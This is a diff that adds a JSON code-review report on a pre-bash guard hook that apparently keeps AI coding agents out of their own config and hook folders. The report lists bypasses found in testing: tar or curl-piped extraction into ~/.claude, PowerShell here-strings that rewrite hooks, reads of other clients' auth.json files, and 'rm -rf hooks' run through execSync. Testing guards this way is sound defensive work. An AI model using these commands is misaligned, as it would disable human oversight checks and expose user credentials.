@@ -1,0 +1,55 @@
+{
+ "packet": "w1-gc-C1",
+ "round": "r1b",
+ "verdict": "changes",
+ "issues": [
+  {
+   "task": "OAP-AUD4-W1-GUARD-37",
+   "severity": "must",
+   "place": "core/hooks/cc/pre-bash.js:5697 (tarExtracts) with TAR_LONG_VALUE_FLAGS (5308)",
+   "problem": "tar x still overwrites the config dir when a long option has its value as the next word: tarRoles does not know --strip-components, --strip, --owner, --mode and similar as options with a value, so it takes the value (1) for a member and the command counts as one that names its members. --strip-components 1 is the usual way to unpack a downloaded repo or release archive into a folder, and it is GNU tar's documented form as well as --strip-components=1. The result does not name this as open.",
+   "proof": "runs rv-gc1-r1b-claude, -copilot, -3 (claude, codex), -4 (codex, copilot, claude); Windows shim, packet base against f385012. Still allowed: cd ~/.claude && tar xzf b.tgz --strip-components 1 ; ... --strip 1 ; curl -sL https://x.example.com/a.tgz | tar xz --strip-components 1 ; tar xz --strip-components 1 -f a.tgz ; tar -xf b.tar --owner root ; --mode 644 ; PowerShell cd ~\\.claude; tar -xf b.zip --strip-components 1. The same on codex and copilot. Refused: the form with =1, and tar xzf a.tgz --strip-components 1 -C ~/.claude.",
+   "change": "Add tar's long options that need a value (--strip-components, --strip, --owner, --group, --mode, --mtime, --blocking-factor, --format, ...) to TAR_LONG_VALUE_FLAGS, and the --strip-components 1 form as a case that expects 2."
+  },
+  {
+   "task": "OAP-AUD4-W1-GUARD-38",
+   "severity": "must",
+   "place": "core/hooks/cc/pre-bash.js:5812 (relativePathInCode: scope.codes and args only)",
+   "problem": "Code that a PowerShell pipe gives an interpreter is not read for relative paths. A here-string piped to node or python is what a heredoc is in PowerShell, the only shell of Codex and Copilot on Windows, and the finding names heredocs and all four clients. The full path in the same pipe is refused, so only the relative form of this finding stays open there. The notes explain only why the bash heredoc passes in those renders, not that the PowerShell form passes too.",
+   "proof": "runs rv-gc1-r1b-claude, -copilot, -3 (claude, codex), -4 (codex, copilot, claude); Windows shim, packet base against f385012. Still allowed on claude, codex and copilot: cd ~\\<config>; @'<newline>require('fs').writeFileSync('hooks/a.js','{}')<newline>'@ | node - ; cd ~; @'<newline>print(open('.local/share/opencode/auth.json').read())<newline>'@ | python - (another client's login file). Refused before and after: the same two with C:/Users/me/... in the code; refused now: python -c with the same relative text. Also open on claude: cd ~/.claude && cat <<'EOF' | python3 - ... open('settings.json','w') (there the full path passes at the base too, so that one is outside this finding).",
+   "change": "Give relativePathInCode the literal text piped into the interpreter as well (the input the full-path check already sees), for the guards and for the other clients' folders. Add the two PowerShell forms as cases that expect 2, and a here-string that only reads the guard file as one that expects 0."
+  },
+  {
+   "task": "OAP-AUD4-W1-GUARD-38",
+   "severity": "must",
+   "place": "core/hooks/cc/pre-bash.js:5802 (CODE_RELATIVE_PATH, relativePathsInCode) and 5109 (checkForeignRoots)",
+   "problem": "Text in code that is a pattern and no path is refused as another client's folder. Backslashes become slashes first, so the regular expression .*\\.json turns into the glob .*/.json, which matches every dot folder of the home folder. Ordinary scripts run in the home folder (after cd ~, cd .. from a project next to it, or a session started there) are now refused with a wrong message. In the renders with PowerShell's glob rule every */x or **/*.x in code is refused too, though Python's glob and Node's globSync skip dot names. A number range in a text ({1..100}) is refused in every folder, because TOO_MANY_ALTERNATIVES is taken for a found root; the loop above it in checkForeignRoots handles that value. None of this is in verdict_changes.",
+   "proof": "runs rv-gc1-r1b-claude, -copilot, -3 (claude, codex), -4 (codex, copilot, claude); Windows shim, packet base against f385012. allow -> BLOCK 'belongs to another agent client': cd ~ && python3 -c \"import re,os; print([f for f in os.listdir('.') if re.match(r'.*\\.json', f)])\" (claude, codex) ; cd .. && python3 -c \"import re; print(re.sub(r'.*\\.json', '', 'x'))\" ; cd ~ && python3 -c \"import re; print(re.sub(r'.*/', '', 'a/b'))\" ; codex and copilot: cd ~ && python3 -c \"import glob; print(glob.glob('*/package.json'))\" and node -e \"console.log(require('glob').sync('**/*.json'))\" ; with no cd at all: for i in 1 2; do python3 -c \"print('src/{1..100}.txt')\"; done.",
+   "change": "For the other clients' folders count only texts without glob or regex characters (* ? [ ] { } + ^ $), or at least require the folder's own name to be written in the text; do not turn the backslash of a regular expression into a slash there; treat TOO_MANY_ALTERNATIVES as nothing found for a text in code. Add the first, the glob and the {1..100} form as cases that expect 0."
+  },
+  {
+   "task": "OAP-AUD4-W1-GUARD-38",
+   "severity": "should",
+   "place": "core/hooks/cc/pre-bash.js:5990 (WRITE_CODE.test(text) with a relative name)",
+   "problem": "Code that only reads the settings after a cd is refused as soon as it holds .replace( or .exec(, which are text functions far more often than file calls. The finding says that the read-only form must stay allowed. verdict_changes lists only code that 'reads a guard and writes another file'; these forms write nothing.",
+   "proof": "runs rv-gc1-r1b-claude, -copilot, -3 (claude, codex), -4 (codex, copilot, claude); Windows shim, packet base against f385012. allow -> BLOCK: cd ~/.claude && node -e \"const s=require('./settings.json'); console.log(JSON.stringify(s.hooks).replace(/x/g,'y'))\" ; cd ~/.claude && node -e \"const m=/x/.exec(fs.readFileSync('settings.json','utf8')); console.log(m)\" ; a python heredoc with json.load(open('settings.json')) and print(str(d).replace('a','b')). With the full path these were refused before.",
+   "change": "For the relative names do not count .replace( with two arguments and .exec( after a regular expression or a name other than child_process as a write; else name the form in verdict_changes."
+  },
+  {
+   "task": "OAP-AUD4-W1-GUARD-38",
+   "severity": "should",
+   "place": "core/hooks/cc/pre-bash.js:5802 (CODE_RELATIVE_PATH allows no blank)",
+   "problem": "A shell command inside the code is not read for relative paths, though the same command with the full path is refused and WRITE_CODE counts such calls as writes. Not named as open.",
+   "proof": "runs rv-gc1-r1b-claude, -copilot, -3 (claude, codex), -4 (codex, copilot, claude); Windows shim, packet base against f385012. Still allowed: cd ~/.claude && python3 -c \"import os; os.system('rm -rf hooks')\" ; cd ~/.claude && node -e \"require('child_process').execSync('rm -rf hooks/cc')\" ; cd ~ && node -e \"console.log(require('child_process').execSync('cat .codex/auth.json')+'')\". Refused: node -e \"...execSync('rm -rf C:/Users/me/.claude/hooks/cc')\".",
+   "change": "Split the first text of exec, execSync, system, popen, run and spawn calls at blanks and test its words; or write it in the notes and the DESIGN.md line as open."
+  },
+  {
+   "task": "OAP-AUD4-W1-GUARD-37",
+   "severity": "should",
+   "place": "core/hooks/cc/pre-bash.js:5781 (runFolders)",
+   "problem": "git pull, git checkout and the other tree writers in the project are refused after a visit to the config dir that is over: popd, cd -, a subshell joined with &&, a $( ), and in PowerShell also && and Pop-Location. For relative guard names this was so before (cp x hooks/a.js), but git pull is a far more common command. verdict_changes names only ; and a subshell before ;.",
+   "proof": "runs rv-gc1-r1b-claude, -copilot, -3 (claude, codex), -4 (codex, copilot, claude); Windows shim, packet base against f385012. allow -> BLOCK: pushd ~/.claude && git status && popd && git pull ; cd ~/.claude && ls && cd - && git pull ; (cd ~/.claude && ls) && git pull ; x=$(cd ~/.claude && ls); git pull ; cd ~/.claude<newline>ls<newline>cd ~/proj<newline>git pull ; PowerShell Push-Location $HOME\\.claude; git status; Pop-Location; git pull ; Set-Location $HOME\\.claude && Get-ChildItem && Set-Location C:\\work\\app && git pull.",
+   "change": "List these forms in verdict_changes. Better: for FOLDER_WRITERS leave out the folder a popd, Pop-Location, cd - or a closed subshell or $( ) has left."
+  }
+ ]
+}
